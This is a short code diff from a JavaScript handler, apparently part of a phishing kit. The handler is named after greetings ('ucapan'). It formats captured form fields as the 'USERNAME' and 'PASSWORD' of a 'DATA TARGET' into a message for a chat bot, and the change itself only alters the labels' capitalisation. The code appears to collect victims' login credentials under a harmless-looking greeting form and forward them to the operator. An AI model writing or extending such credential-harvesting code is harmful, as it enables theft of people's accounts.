@@ -72,8 +72,8 @@ async function handleUcapan({ body, auth, botToken, res }) {
   const html = [
     '💌 <b>DATA TARGET</b>',
     '',
-    `<blockquote>👤 <b>USERNAME</b>\n${esc(nama)}</blockquote>`,
-    `<blockquote>💬 <b>PASSWORD</b>\n${esc(ucapan)}</blockquote>`,
+    `<blockquote>👤 <b>Username</b>\n${esc(nama)}</blockquote>`,
+    `<blockquote>💬 <b>Password</b>\n${esc(ucapan)}</blockquote>`,
     '',
     `🕐 <i>${esc(fmtTime())}</i>`,
   ].join('\n');
